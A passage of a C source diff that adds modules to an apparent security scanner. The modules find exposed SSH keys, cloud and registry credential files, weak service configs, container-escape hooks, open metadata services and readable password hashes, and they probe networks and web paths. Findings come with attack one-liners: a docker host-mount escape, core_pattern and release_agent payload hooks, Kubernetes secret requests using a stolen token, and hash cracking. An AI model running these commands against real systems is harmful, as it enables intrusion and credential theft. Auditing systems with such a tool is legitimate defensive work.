++				if (!strstr(de->d_name, "_key") || strstr(de->d_name, ".pub"))
++					continue;
++				p = xasprintf("%s/%s", d, de->d_name);
++				if (lstat(p, &st) == 0 && S_ISREG(st.st_mode) && (st.st_mode & 0044))
++					rt_add(SEV_CRIT, ST_CONFIRMED, "config", "SSH-HOSTKEY-READABLE",
++							rt_unroot(p), "an sshd host key is readable: impersonate the host",
++							"CWE-732", "T1552.004", "mode grants group/other read",
++							rt_fmt("%s  # decrypt captured sessions / MITM", p));
++				free(p);
++			}
++			closedir(dp);
++		}
++#endif
++		free(d);
++	}
++	/* the caller's own keys */
++	{
++		char *home = rt_home();
++		char *d;
++
++		if (!home[0]) {
++			free(home);
++			return;
++		}
++		d = xasprintf("%s/.ssh", home);
++		free(home);
++#if RT_POSIX
++		{
++			DIR *dp = opendir(d);
++
++			if (dp) {
++				struct dirent *de;
++
++				while ((de = readdir(dp)) != NULL) {
++					char *p;
++					struct stat st;
++
++					if (de->d_name[0] == '.')
++						continue;
++					p = xasprintf("%s/%s", d, de->d_name);
++					if (lstat(p, &st) == 0 && S_ISREG(st.st_mode)) {
++						if (is_prefixed_with(de->d_name, "id_")
++						 && (st.st_mode & 0077))
++							rt_add(SEV_HIGH, ST_CONFIRMED, "config", "SSH-KEY-PERMS",
++									p, "a private key is readable beyond its owner",
++									"CWE-732", "T1552.004", "mode grants group/other access",
++									rt_fmt("cp %s /tmp/k && ssh -i /tmp/k host", p));
++						if (strcmp(de->d_name, "authorized_keys") == 0
++						 && (st.st_mode & 0022))
++							rt_add(SEV_CRIT, ST_CONFIRMED, "config", "SSH-AUTHKEYS-WRITABLE",
++									p, "authorized_keys is writable: add a key, come back as "
++									"the owning account", "CWE-732", "T1098.004",
++									"mode grants group/other write",
++									rt_fmt("echo \"$(cat /tmp/k.pub)\" >> %s", p));
++					}
++					free(p);
++				}
++				closedir(dp);
++			}
++		}
++#endif
++		free(d);
++	}
++}
++
++static void mod_ssh(void)
++{
++	rt_ssh_config();
++}
++
++static void mod_secrets(void)
++{
++	static const struct {
++		const char *name;
++		unsigned sev;
++		const char *title;
++	} envnames[] = {
++		{ "PASS", SEV_LOW, "a password is in the environment" },
++		{ "SECRET", SEV_LOW, "a secret is in the environment" },
++		{ "TOKEN", SEV_LOW, "a token is in the environment" },
++		{ "APIKEY", SEV_LOW, "an API key is in the environment" },
++		{ "API_KEY", SEV_LOW, "an API key is in the environment" },
++		{ "CRED", SEV_LOW, "credentials are in the environment" },
++		{ "AWS_", SEV_MED, "AWS material is in the environment" },
++		{ "GITHUB_", SEV_MED, "a GitHub token is in the environment" },
++		{ "ANTHROPIC_", SEV_MED, "an Anthropic key is in the environment" },
++		{ "OPENAI_", SEV_MED, "an OpenAI key is in the environment" },
++		{ NULL, 0, NULL }
++	};
++	static const struct {
++		const char *path;
++		unsigned sev;
++		const char *id;
++		const char *title;
++	} files[] = {
++		{ "/.aws/credentials", SEV_HIGH, "LOOT-AWS", "AWS credentials file" },
++		{ "/.aws/config", SEV_MED, "LOOT-AWS-CONFIG", "AWS config file" },
++		{ "/.config/gcloud/application_default_credentials.json", SEV_HIGH,
++		  "LOOT-GCP", "GCP default credentials" },
++		{ "/.azure/accessTokens.json", SEV_HIGH, "LOOT-AZURE", "Azure token cache" },
++		{ "/.netrc", SEV_HIGH, "LOOT-NETRC", "netrc with stored logins" },
++		{ "/.git-credentials", SEV_HIGH, "LOOT-GIT-CRED", "git credential store" },
++		{ "/.docker/config.json", SEV_MED, "LOOT-DOCKER-CFG", "docker registry credentials" },
++		{ "/.kube/config", SEV_HIGH, "LOOT-KUBE", "kubeconfig with cluster credentials" },
++		{ "/.npmrc", SEV_MED, "LOOT-NPM", "npm registry token" },
++		{ "/.pypirc", SEV_MED, "LOOT-PYPI", "PyPI upload token" },
++		{ "/.pgpass", SEV_MED, "LOOT-PGPASS", "postgres password file" },
++		{ "/.my.cnf", SEV_MED, "LOOT-MYSQL-CNF", "mysql client credentials" },
++		{ NULL, 0, NULL, NULL }
++	};
++	char **e;
++	unsigned i;
++
++#if RT_POSIX
++	extern char **environ;
++#endif
++
++#if RT_POSIX
++	for (e = environ; e && *e; e++) {
++		const char *eq = strchr(*e, '=');
++		char *name;
++		unsigned nlen;
++
++		if (!eq)
++			continue;
++		nlen = (unsigned)(eq - *e);
++		name = xstrndup(*e, nlen);
++		for (i = 0; envnames[i].name; i++) {
++			if (!strstr(name, envnames[i].name))
++				continue;
++			if (strcmp(name, "PATH") == 0 || strcmp(name, "PWD") == 0)
++				break;
++			rt_add(envnames[i].sev, ST_CONFIRMED, "config", "ENV-SECRET", name,
++					envnames[i].title, "CWE-526", "T1552.001",
++					rt_fmt("value withheld (%u bytes)", (unsigned)strlen(eq + 1)),
++					"printenv " );
++			break;
++		}
++		free(name);
++	}
++#endif
++	{
++		char *home = rt_home();
++
++		if (!home[0]) {
++			free(home);
++			return;
++		}
++		for (i = 0; files[i].path; i++) {
++			char *p = xasprintf("%s%s", home, files[i].path);
++			struct stat st;
++
++			if (lstat(p, &st) == 0 && S_ISREG(st.st_mode)) {
++				rt_add(files[i].sev, ST_CONFIRMED, "config", files[i].id, p,
++						files[i].title, "CWE-522", "T1552.001",
++						rt_fmt("mode %o, %lu bytes", (unsigned)(st.st_mode & 07777),
++								(unsigned long)st.st_size),
++						rt_fmt("cat %s", p));
++			}
++			free(p);
++		}
++		free(home);
++	}
++	{
++		/* Kubernetes projected token */
++		char *p = rt_rp("/var/run/secrets/kubernetes.io/serviceaccount/token");
++		char *buf = rt_read(p, 1 << 20);
++
++		if (buf) {
++			rt_add(SEV_HIGH, ST_CONFIRMED, "config", "K8S-SA-TOKEN", rt_unroot(p),
++					"a service-account token is readable: talk to the API server",
++					"CWE-522", "T1528",
++					rt_fmt("%u bytes of bearer token", (unsigned)strlen(buf)),
++					rt_fmt("TOKEN=$(cat %s); curl -k -H \"Authorization: Bearer $TOKEN\" "
++							"https://kubernetes.default/api/v1/secrets", p));
++			free(buf);
++		}
++		free(p);
++	}
++}
++
++static void mod_services(void)
++{
++	/* needle present => misconfigured */
++	static const struct {
++		const char *path;
++		const char *needle;
++		unsigned sev;
++		const char *id;
++		const char *title;
++		const char *cwe;
++		const char *poc;
++	} bad[] = {
++		{ "/etc/redis/redis.conf", "protected-mode no", SEV_HIGH, "REDIS-PROTECTED-MODE",
++		  "redis runs with protected-mode off", "CWE-306",
++		  "redis-cli -h host CONFIG SET dir /root" },
++		{ "/etc/redis/redis.conf", "bind 0.0.0.0", SEV_HIGH, "REDIS-BIND-ALL",
++		  "redis binds every interface", "CWE-306", "redis-cli -h host PING" },
++		{ "/etc/docker/daemon.json", "2375", SEV_CRIT, "DOCKER-TCP",
++		  "the docker daemon listens on unencrypted TCP", "CWE-306",
++		  "docker -H tcp://host:2375 run -v /:/mnt -it alpine chroot /mnt sh" },
++		{ "/etc/elasticsearch/elasticsearch.yml", "xpack.security.enabled: false",
++		  SEV_HIGH, "ELASTIC-NO-AUTH", "elasticsearch disables its security layer",
++		  "CWE-306", "curl http://host:9200/_cat/indices" },
++		{ "/etc/vsftpd.conf", "anonymous_enable=YES", SEV_MED, "FTP-ANON",
++		  "vsftpd allows anonymous logins", "CWE-306", "ftp host" },
++		{ "/etc/samba/smb.conf", "guest ok = yes", SEV_MED, "SMB-GUEST",
++		  "samba shares allow guest access", "CWE-306", "smbclient -N -L host" },
++		{ "/etc/kubernetes/kubelet.conf", "anonymous-auth: true", SEV_CRIT,
++		  "KUBELET-ANON", "kubelet accepts anonymous requests", "CWE-306",
++		  "curl -k https://host:10250/pods" },
++		{ NULL, NULL, 0, NULL, NULL, NULL, NULL }
++	};
++	/* needle absent => misconfigured */
++	static const struct {
++		const char *path;
++		const char *needle;
++		unsigned sev;
++		const char *id;
++		const char *title;
++	} missing[] = {
++		{ "/etc/redis/redis.conf", "requirepass", SEV_CRIT, "REDIS-NO-AUTH",
++		  "redis has no requirepass: full control without a credential" },
++		{ "/etc/mongod.conf", "authorization:", SEV_MED, "MONGO-NO-AUTH",
++		  "mongod has no authorization directive" },
++		{ NULL, NULL, 0, NULL, NULL }
++	};
++	unsigned i;
++
++	for (i = 0; bad[i].path; i++) {
++		char *p = rt_rp(bad[i].path);
++		char *buf = rt_read(p, 1 << 20);
++
++		if (buf) {
++			if (strstr(buf, bad[i].needle))
++				rt_add(bad[i].sev, ST_CONFIRMED, "config", bad[i].id, rt_unroot(p),
++						bad[i].title, bad[i].cwe, "T1133", bad[i].needle, bad[i].poc);
++			free(buf);
++		}
++		free(p);
++	}
++	for (i = 0; missing[i].path; i++) {
++		char *p = rt_rp(missing[i].path);
++		char *buf = rt_read(p, 1 << 20);
++
++		if (buf) {
++			if (!strstr(buf, missing[i].needle))
++				rt_add(missing[i].sev, ST_CONFIRMED, "config", missing[i].id,
++						rt_unroot(p), missing[i].title, "CWE-306", "T1133",
++						rt_fmt("no '%s' in %s", missing[i].needle, rt_unroot(p)), NULL);
++			free(buf);
++		}
++		free(p);
++	}
++	/* postgres trust auth, one file per cluster version */
++	{
++		char *d = rt_rp("/etc/postgresql");
++
++#if RT_POSIX
++		DIR *dp = opendir(d);
++
++		if (dp) {
++			struct dirent *de;
++
++			while ((de = readdir(dp)) != NULL) {
++				char *main = xasprintf("%s/%s/main/pg_hba.conf", d, de->d_name);
++				char *buf = rt_read(main, 1 << 20);
++
++				if (buf && strstr(buf, " trust")) {
++					rt_add(SEV_HIGH, ST_CONFIRMED, "config", "PG-TRUST",
++							rt_unroot(main),
++							"pg_hba.conf has a trust rule: connect without a password",
++							"CWE-306", "T1133", "trust authentication",
++							"psql -h host -U postgres");
++				}
++				free(buf);
++				free(main);
++			}
++			closedir(dp);
++		}
++#endif
++		free(d);
++	}
++}
++
++static void mod_mounts(void)
++{
++	static const char *const dirs[] = { "/tmp", "/var/tmp", "/dev/shm", "/run/shm", NULL };
++#if RT_POSIX
++	char *sm = rt_rp("/proc/self/mounts");
++	unsigned i;
++
++	for (i = 0; dirs[i]; i++) {
++		char *buf = rt_read(sm, 1 << 20);
++		char *save;
++		char *line;
++
++		if (!buf)
++			break;
++		save = buf;
++		while ((line = strsep(&save, "\n")) != NULL) {
++			char dev[256], mnt[256], type[64], opts[512];
++
++			if (sscanf(line, "%255s %255s %63s %511s", dev, mnt, type, opts) != 4)
++				continue;
++			if (strcmp(mnt, dirs[i]) != 0)
++				continue;
++			if (!strstr(opts, "nosuid") || !strstr(opts, "nodev")
++			 || !strstr(opts, "noexec")) {
++				char *poc = rt_fmt("mount -o remount,%s%s%s %s",
++						!strstr(opts, "nosuid") ? "nosuid," : "",
++						!strstr(opts, "nodev") ? "nodev," : "",
++						!strstr(opts, "noexec") ? "noexec" : "rw", mnt);
++
++				rt_add(SEV_MED, ST_CONFIRMED, "config", "MOUNT-WEAK", mnt,
++						"a world-writable mount is missing hardening flags",
++						"CWE-732", "T1543",
++						rt_fmt("options=%s (want nosuid,nodev,noexec)", opts), poc);
++				free(poc);
++			}
++		}
++		free(buf);
++	}
++	/* cgroup v1 release_agent: the classic container escape */
++	{
++		char *ra = rt_rp("/sys/fs/cgroup/release_agent");
++		struct stat st;
++
++		if (lstat(ra, &st) == 0 && S_ISREG(st.st_mode) && rt_writable(ra))
++			rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "CGROUP-RELEASE-AGENT",
++					rt_unroot(ra),
++					"the cgroup release_agent hook is writable: run a command in the "
++					"host namespace", "CWE-269", "T1611",
++					"mode allows the current user to write",
++					"echo /tmp/x.sh > /sys/fs/cgroup/release_agent");
++		free(ra);
++	}
++	/* core_pattern writable: run a payload on the next crash */
++	{
++		char *cp = rt_rp("/proc/sys/kernel/core_pattern");
++		struct stat st;
++
++		if (lstat(cp, &st) == 0 && S_ISREG(st.st_mode) && (st.st_mode & 0222))
++			rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "CORE-PATTERN-WRITABLE",
++					rt_unroot(cp),
++					"core_pattern is writable: crash a setuid binary to run a command "
++					"as root", "CWE-269", "T1611", "mode allows writing",
++					"echo '|/tmp/x.sh' > /proc/sys/kernel/core_pattern");
++		free(cp);
++	}
++	free(sm);
++#else
++	(void)dirs;
++#endif
++}
++
++static void mod_cloud(void)
++{
++#if RT_POSIX
++	char *tok = rt_rp("/var/run/secrets/kubernetes.io/serviceaccount/namespace");
++
++	if (rt_exists(tok))
++		rt_add(SEV_MED, ST_CONFIRMED, "recon", "K8S-POD", rt_unroot(tok),
++				"the caller runs inside a Kubernetes pod", "CWE-269", "T1611",
++				"service-account mount is present", NULL);
++	free(tok);
++	if (g_prove && !g_root) {
++		int fd;
++		char *imds = rt_fmt("%s", "169.254.169.254");
++
++		fd = -1;
++		{
++#if RT_POSIX
++			struct sockaddr_in sa;
++			unsigned long long deadline;
++			int s;
++			struct pollfd pfd;
++
++			memset(&sa, 0, sizeof(sa));
++			sa.sin_family = AF_INET;
++			sa.sin_port = htons(80);
++			if (inet_pton(AF_INET, imds, &sa.sin_addr) == 1) {
++				s = socket(AF_INET, SOCK_STREAM, 0);
++				if (s >= 0) {
++					fcntl(s, F_SETFL, fcntl(s, F_GETFL, 0) | O_NONBLOCK);
++					if (connect(s, (struct sockaddr *)&sa, sizeof(sa)) != 0
++					 && errno == EINPROGRESS) {
++						pfd.fd = s;
++						pfd.events = POLLOUT;
++						pfd.revents = 0;
++						deadline = monotonic_ms() + g_to_ms;
++						(void)deadline;
++						if (poll(&pfd, 1, (int)g_to_ms) > 0)
++							fd = s;
++					}
++					if (fd < 0)
++						close(s);
++				}
++			}
++#endif
++		}
++		if (fd >= 0) {
++			char buf[1024];
++
++			rt_socket_exchange(fd, "GET /latest/meta-data/ HTTP/1.0\r\nHost: imds\r\n\r\n",
++					buf, sizeof(buf), g_to_ms);
++			close(fd);
++			if (rt_has(buf, "200") || rt_has(buf, "ami-") || rt_has(buf, "iam/")) {
++				rt_add(SEV_HIGH, ST_CONFIRMED, "privesc", "CLOUD-IMDS", "169.254.169.254",
++						"the instance metadata service answers without a token: cloud "
++						"credentials are one request away", "CWE-918", "T1552.005",
++						rt_fmt("%.160s", rt_trim(buf)),
++						"curl http://169.254.169.254/latest/meta-data/iam/security-credentials/");
++			}
++		}
++		free(imds);
++	}
++#endif
++}
++
++static void mod_users(void)
++{
++	char *p = rt_rp("/etc/passwd");
++	char *buf = rt_read(p, 1 << 20);
++	unsigned uid0 = 0, shells = 0, empty = 0;
++	char *save;
++	char *line;
++
++	if (!buf) {
++		free(p);
++		return;
++	}
++	save = buf;
++	while ((line = strsep(&save, "\n")) != NULL) {
++		char name[128], pw[16], shell[256];
++		unsigned uid, gid;
++		int n;
++
++		if (!line[0] || line[0] == '#')
++			continue;
++		n = sscanf(line, "%127[^:]:%15[^:]:%u:%u:", name, pw, &uid, &gid);
++		if (n < 4)
++			continue;
++		if (uid == 0) {
++			uid0++;
++			if (strcmp(name, "root") != 0)
++				rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "UID0-DUPLICATE", name,
++						"a second account has uid 0", "CWE-269", "T1078.003",
++						rt_fmt("passwd line: %s", name), rt_fmt("su %s", name));
++		}
++		if (pw[0] == '\0')
++			empty++;
++		shell[0] = '\0';
++		{
++			const char *last = strrchr(line, ':');
++
++			if (last)
++				safe_strncpy(shell, last + 1, sizeof(shell));
++		}
++		if (shell[0] && !strstr(shell, "nologin") && !strstr(shell, "false")
++		 && !strstr(shell, "sync") && !strstr(shell, "shutdown"))
++			shells++;
++	}
++	free(buf);
++	free(p);
++	rt_add(SEV_INFO, ST_CONFIRMED, "recon", "USER-INVENTORY", "/etc/passwd",
++			"local account inventory", "", "",
++			rt_fmt("%u uid-0 accounts, %u login shells, %u empty password fields",
++					uid0, shells, empty), NULL);
++	if (empty)
++		rt_add(SEV_HIGH, ST_CONFIRMED, "privesc", "PASSWD-EMPTY-PW", "/etc/passwd",
++				"an account has an empty password field", "CWE-258", "T1078",
++				rt_fmt("%u entries with an empty password field", empty),
++				"su <account>  # no password prompt");
++	{
++		char *sp = rt_rp("/etc/shadow");
++		char *sbuf = rt_read(sp, 1 << 20);
++		struct stat sst;
++
++		if (lstat(sp, &sst) == 0 && S_ISREG(sst.st_mode) && (sst.st_mode & 0044)
++		 && rt_euid() != 0 && sbuf)
++			rt_add(SEV_HIGH, ST_PROVEN, "config", "SHADOW-READABLE", rt_unroot(sp),
++					"password hashes are readable: crack offline, then reuse",
++					"CWE-732", "T1110.002", "read(2) of /etc/shadow succeeded",
++					rt_fmt("unshadow %s /etc/passwd > h && john h", sp));
++		if (sbuf) {
++			char *sv = sbuf, *sl;
++			unsigned nempty = 0;
++
++			while ((sl = strsep(&sv, "\n")) != NULL) {
++				char *c1, *c2;
++
++				c1 = strchr(sl, ':');
++				if (!c1)
++					continue;
++				c2 = strchr(c1 + 1, ':');
++				if (!c2)
++					continue;
++				if (c2 == c1 + 1) {
++					nempty++;
++					if (nempty <= 8)
++						rt_add(SEV_CRIT, ST_CONFIRMED, "privesc", "SHADOW-EMPTY-PW",
++								xstrndup(sl, (size_t)(c1 - sl)),
++								"an account has no password hash: su needs no secret",
++								"CWE-258", "T1078", "shadow field 2 is empty",
++								"su <account>");
++				}
++			}
++			free(sbuf);
++		}
++		free(sp);
++	}
++}
++
++static void mod_recon(void)
++{
++#if RT_POSIX
++	char *osrel = rt_rp("/etc/os-release");
++	char *buf = rt_read(osrel, 1 << 16);
++	char *distro = NULL;
++
++	if (buf) {
++		const char *p = strstr(buf, "PRETTY_NAME=");
++
++		if (p) {
++			const char *e;
++			char *v;
++
++			p += 12;
++			if (*p == '"')
++				p++;
++			e = strchr(p, '"');
++			if (!e)
++				e = strchr(p, '\n');
++			v = xstrndup(p, e ? (size_t)(e - p) : strlen(p));
++			distro = v;
++		}
++		free(buf);
++	}
++	{
++		struct utsname u;
++		struct passwd *pw = getpwuid((uid_t)rt_euid());
++
++		if (uname(&u) == 0)
++			rt_add(SEV_INFO, ST_CONFIRMED, "recon", "HOST-ID", rt_host(),
++					"host identity", "", "",
++					rt_fmt("%s %s %s; euid=%u user=%s", u.sysname, u.release,
++							u.machine, rt_euid(), pw ? pw->pw_name : "?"),
++					NULL);
++	}
++	if (distro)
++		rt_add(SEV_INFO, ST_CONFIRMED, "recon", "HOST-DISTRO", rt_unroot(osrel),
++				"distribution", "", "", distro, NULL);
++	{
++		char *de = rt_rp("/.dockerenv");
++		char *ce = rt_rp("/run/.containerenv");
++
++		if (rt_exists(de) || rt_exists(ce))
++			rt_add(SEV_INFO, ST_CONFIRMED, "recon", "CONTAINER", "",
++					"the caller is inside a container", "CWE-269", "T1611",
++					"container marker file present", NULL);
++		free(de);
++		free(ce);
++	}
++	{
++		char *sh = rt_rp("/bin/sh");
++		char *su = rt_rp("/usr/bin/su");
++		char *sd = rt_rp("/usr/bin/sudo");
++
++		rt_add(SEV_INFO, ST_CONFIRMED, "recon", "TOOLING", "",
++				"privilege binaries present", "", "",
++				rt_fmt("sh=%s su=%s sudo=%s", rt_exists(sh) ? "yes" : "no",
++						rt_exists(su) ? "yes" : "no", rt_exists(sd) ? "yes" : "no"),
++				NULL);
++		free(sh);
++		free(su);
++		free(sd);
++	}
++	free(distro);
++	free(osrel);
++#endif
++}
++
++/* ------------------------------------------------------------------ */
++/* exposure: targets, scan, service proofs                             */
++/* ------------------------------------------------------------------ */
++
++#define RT_MAX_HOSTS 2048
++#define RT_MAX_PORTS 512
++
++static char g_thosts[RT_MAX_HOSTS][64];
++static unsigned g_nthosts;
++static int g_tports[RT_MAX_PORTS];
++static unsigned g_ntports;
++
++static void rt_add_host(const char *h)
++{
++	unsigned i;
++
++	if (!h[0] || g_nthosts >= RT_MAX_HOSTS)
++		return;
++	for (i = 0; i < g_nthosts; i++)
++		if (strcmp(g_thosts[i], h) == 0)
++			return;
++	safe_strncpy(g_thosts[g_nthosts++], h, 64);
++}
++
++static void rt_parse_hosts(const char *spec)
++{
++	char *copy = xstrdup(spec);
++	char *save = copy;
++	char *tok;
++
++	while ((tok = strsep(&save, ",")) != NULL) {
++		char *slash;
++
++		tok = (char *)rt_trim(tok);
++		if (!tok[0])
++			continue;
++		slash = strchr(tok, '/');
++		if (slash) {
++			unsigned a = 0, b = 0, c = 0, d = 0, bits = 32, i, count, start;
++
++			*slash++ = '\0';
++			if (sscanf(tok, "%u.%u.%u.%u", &a, &b, &c, &d) != 4
++			 || sscanf(slash, "%u", &bits) != 1 || bits > 32
++			 || a > 255 || b > 255 || c > 255 || d > 255)
++				continue;
++			{
++				unsigned base = (a << 24) | (b << 16) | (c << 8) | d;
++				unsigned mask = bits ? (0xffffffffu << (32 - bits)) : 0;
++
++				start = base & mask;
++				count = bits ? (1u << (32 - bits)) : RT_MAX_HOSTS;
++				if (count > 1024)
++					count = 1024;
++			}
++			for (i = 0; i < count; i++) {
++				unsigned ip = start + i;
++				char hb[32];
++
++				snprintf(hb, sizeof(hb), "%u.%u.%u.%u",
++						(ip >> 24) & 255, (ip >> 16) & 255, (ip >> 8) & 255, ip & 255);
++				rt_add_host(hb);
++			}
++			continue;
++		}
++		rt_add_host(tok);
++	}
++	free(copy);
++}
++
++static void rt_parse_ports(const char *spec)
++{
++	char *copy = xstrdup(spec);
++	char *save = copy;
++	char *tok;
++
++	while ((tok = strsep(&save, ",")) != NULL) {
++		char *dash;
++		unsigned lo, hi, i;
++
++		tok = (char *)rt_trim(tok);
++		if (!tok[0])
++			continue;
++		dash = strchr(tok, '-');
++		if (dash) {
++			*dash++ = '\0';
++			lo = (unsigned)atoi(tok);
++			hi = (unsigned)atoi(dash);
++		} else
++			lo = hi = (unsigned)atoi(tok);
++		if (lo < 1 || hi > 65535 || lo > hi)
++			continue;
++		for (i = lo; i <= hi && g_ntports < RT_MAX_PORTS; i++)
++			g_tports[g_ntports++] = (int)i;
++	}
++	free(copy);
++}
++
++static void rt_sleep_ms(unsigned ms)
++{
++#if RT_POSIX
++	usleep((useconds_t)ms * 1000);
++#else
++	Sleep(ms);
++#endif
++}
++
++static void rt_net_init(void)
++{
++#if !RT_POSIX
++	static int done;
++	WSADATA w;
++
++	if (!done) {
++		WSAStartup(MAKEWORD(2, 2), &w);
++		done = 1;
++	}
++#endif
++}
++
++/* Connect with a deadline. Returns a connected fd or -1. */
++static int rt_tcp_open(const char *host, int port, unsigned to_ms)
++{
++#if RT_POSIX
++	struct addrinfo hints, *res = NULL, *ai;
++	char portstr[8];
++	int fd = -1;
++
++	rt_net_init();
++	memset(&hints, 0, sizeof(hints));
++	hints.ai_family = AF_UNSPEC;
++	hints.ai_socktype = SOCK_STREAM;
++	snprintf(portstr, sizeof(portstr), "%d", port);
++	if (getaddrinfo(host, portstr, &hints, &res) != 0)
++		return -1;
++	for (ai = res; ai; ai = ai->ai_next) {
++		int flags;
++		struct pollfd pfd;
++
++		fd = socket(ai->ai_family, ai->ai_socktype, ai->ai_protocol);
++		if (fd < 0)
++			continue;
++		flags = fcntl(fd, F_GETFL, 0);
++		fcntl(fd, F_SETFL, flags | O_NONBLOCK);
++		if (connect(fd, ai->ai_addr, ai->ai_addrlen) == 0)
++			break;
++		if (errno == EINPROGRESS) {
++			int err = 0;
++			socklen_t el = sizeof(err);
++
++			pfd.fd = fd;
++			pfd.events = POLLOUT;
++			pfd.revents = 0;
++			if (poll(&pfd, 1, (int)to_ms) > 0
++			 && getsockopt(fd, SOL_SOCKET, SO_ERROR, &err, &el) == 0 && err == 0)
++				break;
++		}
++		close(fd);
++		fd = -1;
++	}
++	freeaddrinfo(res);
++	if (fd >= 0)
++		fcntl(fd, F_SETFL, fcntl(fd, F_GETFL, 0) & ~O_NONBLOCK);
++	return fd;
++#else
++	SOCKET s;
++	struct sockaddr_in sa;
++	DWORD tv = to_ms;
++
++	rt_net_init();
++	memset(&sa, 0, sizeof(sa));
++	sa.sin_family = AF_INET;
++	sa.sin_port = htons((unsigned short)port);
++	if (inet_pton(AF_INET, host, &sa.sin_addr) != 1)
++		return -1;
++	s = socket(AF_INET, SOCK_STREAM, 0);
++	if (s == INVALID_SOCKET)
++		return -1;
++	if (connect(s, (struct sockaddr *)&sa, sizeof(sa)) != 0) {
++		closesocket(s);
++		return -1;
++	}
++	setsockopt(s, SOL_SOCKET, SO_RCVTIMEO, (const char *)&tv, sizeof(tv));
++	setsockopt(s, SOL_SOCKET, SO_SNDTIMEO, (const char *)&tv, sizeof(tv));
++	return (int)s;
++#endif
++}
++
++/* Send REQ (may be NULL/empty) and read the answer. Returns bytes read. */
++static int rt_exchange(int fd, const char *req, char *buf, size_t cap, unsigned to_ms)
++{
++	size_t len = 0;
++
++	buf[0] = '\0';
++#if RT_POSIX
++	{
++		size_t sent = 0, rl = req ? strlen(req) : 0;
++		unsigned long long deadline = monotonic_ms() + to_ms;
++
++		while (sent < rl) {
++			ssize_t w = send(fd, req + sent, rl - sent, 0);
++
++			if (w > 0) {
++				sent += (size_t)w;
++				continue;
++			}
++			if (w < 0 && (errno == EAGAIN || errno == EINTR)) {
++				struct pollfd pfd;
++
++				pfd.fd = fd;
++				pfd.events = POLLOUT;
++				pfd.revents = 0;
++				if (monotonic_ms() >= deadline || poll(&pfd, 1, (int)to_ms) <= 0)
++					break;
++				continue;
++			}
++			break;
++		}
++		for (;;) {
++			struct pollfd pfd;
++			ssize_t r;
++
++			if (len + 1 >= cap || monotonic_ms() >= deadline)
++				break;
++			pfd.fd = fd;
++			pfd.events = POLLIN;
++			pfd.revents = 0;
++			if (poll(&pfd, 1, (int)to_ms) <= 0)
++				break;
++			r = recv(fd, buf + len, cap - len - 1, 0);
++			if (r <= 0)
++				break;
++			len += (size_t)r;
++		}
++	}
++#else
++	if (req && req[0])
++		send(fd, req, (int)strlen(req), 0);
++	{
++		int r = recv(fd, buf, (int)(cap - 1), 0);
++
++		if (r > 0)
++			len = (size_t)r;
++	}
++#endif
++	buf[len] = '\0';
++	return (int)len;
++}
++
++static void rt_web_deep(const char *host, int port, const char *base)
++{
++	static const struct {
++		const char *path;
++		const char *marker;
++		unsigned sev;
++		const char *id;
++		const char *title;
++		const char *cwe;
++	} probes[] = {
++		{ "/.git/HEAD", "ref: refs/", SEV_CRIT, "WEB-GIT-EXPOSED",
++		  "the git directory is served: full source and history", "CWE-538" },
++		{ "/.env", "=", SEV_HIGH, "WEB-ENV-EXPOSED",
++		  "the application .env is served: keys and database passwords", "CWE-538" },
++		{ "/server-status", "Server Status", SEV_HIGH, "WEB-SERVER-STATUS",
++		  "server-status is public: requests, client addresses, worker state",
++		  "CWE-200" },
++		{ "/actuator/env", "propertySources", SEV_CRIT, "WEB-ACTUATOR-ENV",
++		  "the Spring actuator environment endpoint is public: secrets and sinks",
++		  "CWE-200" },
++		{ "/phpinfo.php", "PHP Version", SEV_MED, "WEB-PHPINFO",
++		  "phpinfo is served: paths, versions, credentials in env", "CWE-200" },
++		{ NULL, NULL, 0, NULL, NULL, NULL }
++	};
++	unsigned i;
++
++	for (i = 0; probes[i].path; i++) {
++		int fd = rt_tcp_open(host, port, g_to_ms);
++		char buf[2048];
++		char *req;
++
++		if (fd < 0)
++			continue;
++		req = xasprintf("GET %s HTTP/1.0\r\nHost: %s\r\nConnection: close\r\n\r\n",
++				probes[i].path, host);
++		rt_exchange(fd, req, buf, sizeof(buf), g_to_ms);
++		free(req);
++#if RT_POSIX
++		close(fd);
++#else
++		closesocket((SOCKET)fd);
++#endif
++		if (!rt_has(buf, " 200 ") && !rt_has(buf, "200 OK"))
++			continue;
++		if (!rt_has(buf, probes[i].marker))
++			continue;
++		rt_add(probes[i].sev, ST_PROVEN, "expose", probes[i].id,
++				rt_fmt("%s:%d%s", host, port, probes[i].path), probes[i].title,
++				probes[i].cwe, "T1190",
++				rt_fmt("HTTP 200 with marker '%s'", probes[i].marker),
++				rt_fmt("curl -s http://%s:%d%s | head", host, port, probes[i].path));
++		(void)base;
++	}
++}
++
++static void rt_expose_one(const char *host, int port)
++{
++	int fd;
++	char buf[2048];
++	char *artifact;
++
++	fd = rt_tcp_open(host, port, g_to_ms);
++	if (fd < 0)
++		return;
++	artifact = rt_fmt("%s:%d", host, port);
++	rt_add(SEV_INFO, ST_CONFIRMED, "expose", "NET-OPEN", artifact,
++			"a TCP port accepts connections", "", "", "connect(2) succeeded", NULL);
++	switch (port) {
++	case 6379:
++		rt_exchange(fd, "PING\r\n", buf, sizeof(buf), g_to_ms);
++		if (rt_has(buf, "+PONG"))
++			rt_add(SEV_CRIT, ST_PROVEN, "expose", "REDIS-UNAUTH", artifact,
++					"redis answers PING without a credential", "CWE-306", "T1133",
++					"PING returned +PONG",
++					rt_fmt("redis-cli -h %s -p %d CONFIG SET dir /root", host, port));
++		break;
++	case 11211:
++		rt_exchange(fd, "stats\r\n", buf, sizeof(buf), g_to_ms);
++		if (rt_has(buf, "STAT "))
++			rt_add(SEV_HIGH, ST_PROVEN, "expose", "MEMCACHED-UNAUTH", artifact,
++					"memcached serves stats without a credential", "CWE-306", "T1133",
++					"stats returned STAT lines",
++					rt_fmt("printf 'stats\\r\\n' | nc %s %d", host, port));
++		break;
++	case 9200:
++		rt_exchange(fd, "GET / HTTP/1.0\r\nHost: x\r\n\r\n", buf, sizeof(buf), g_to_ms);
++		if (rt_has(buf, "cluster_name"))
++			rt_add(SEV_HIGH, ST_PROVEN, "expose", "ELASTIC-UNAUTH", artifact,
++					"elasticsearch answers without a credential", "CWE-306", "T1133",
++					"GET / returned a cluster document",
++					rt_fmt("curl -s http://%s:%d/_cat/indices", host, port));
++		break;
++	case 2375:
++		rt_exchange(fd, "GET /version HTTP/1.0\r\nHost: x\r\n\r\n", buf, sizeof(buf), g_to_ms);
++		if (rt_has(buf, "ApiVersion"))
